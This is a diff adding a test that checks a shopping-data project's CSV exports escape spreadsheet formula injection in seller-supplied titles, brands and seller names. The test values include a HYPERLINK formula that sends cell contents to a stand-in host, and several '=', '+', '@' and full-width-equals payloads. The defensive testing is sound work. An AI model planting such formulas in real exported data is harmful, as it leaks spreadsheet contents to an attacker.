@@ -28,6 +28,8 @@ from sqlalchemy import select  # noqa: E402
 from shoppinghub.db.models import CanonicalProduct  # noqa: E402
 from shoppinghub.db.session import init_db, session_scope  # noqa: E402
 from shoppinghub.pipeline.export import (  # noqa: E402
+    BomLine,
+    BomResult,
     export_bom_csv,
     export_offers_csv,
     export_products_csv,
@@ -178,6 +180,44 @@ def run() -> int:
         check("bom csv has a TOTAL row", bom_rows[-1]["line"], "TOTAL")
         check("total value present", bom_rows[-1]["line_total_usd"], "36")
         check("unmatched line still exported", len(bom_rows), 3)
+
+    print()
+    print("text from a seller is never a formula in the spreadsheet")
+    evil = '=HYPERLINK("http://x.test?"&A1,"Sprocket Gamma")'
+    with session_scope() as s:
+        ctx = IngestContext(s)
+        ctx.images._fetcher = NoImages()
+        offer = ingest_offer(ctx, RawOffer(
+            site_key="banggood", site_product_id="csv-evil",
+            url="https://www.banggood.com/evil-p-9.html", title="Sprocket Gamma",
+            currency="USD", price_min=4.5, moq=1, detail_fetched=True,
+        ), fetch_images=False)
+        product = offer.canonical
+        product.title_en = evil
+        product.brand, product.model, product.mpn = "+1+1", "@SUM(A1)", "-2+3"
+        offer.title_en, offer.seller_name = evil, "\t=1+1"
+        s.flush()
+
+        row = next(csv.DictReader(io.StringIO(export_products_csv(s, [product]))))
+        check("product title", row["product"], "'" + evil)
+        check("brand, model and part number", (row["brand"], row["model"], row["mpn"]),
+              ("'+1+1", "'@SUM(A1)", "'-2+3"))
+        check("numbers stay numbers", row["best_unit_usd"], "4.5")
+
+        row = next(csv.DictReader(io.StringIO(export_offers_csv(s, product))))
+        check("listing title and seller", (row["title"], row["seller"]), ("'" + evil, "'\t=1+1"))
+        check("the address is unchanged", row["url"], "https://www.banggood.com/evil-p-9.html")
+        offer.title_en = "\uff1d1+1"
+        row = next(csv.DictReader(io.StringIO(export_offers_csv(s, product))))
+        check("a wide = counts too, as Excel reads it in Chinese and Japanese",
+              row["title"], "'\uff1d1+1")
+        offer.title_en = "Sprocket = 4 - 2"
+        row = next(csv.DictReader(io.StringIO(export_offers_csv(s, product))))
+        check("a title with = inside is unchanged", row["title"], "Sprocket = 4 - 2")
+
+        result = BomResult(lines=[BomLine(query="=1+1", qty=1, product=product)])
+        row = next(csv.DictReader(io.StringIO(export_bom_csv(result))))
+        check("parts list line and product", (row["line"], row["product"]), ("'=1+1", "'" + evil))
 
     print()
     print("=" * 62)
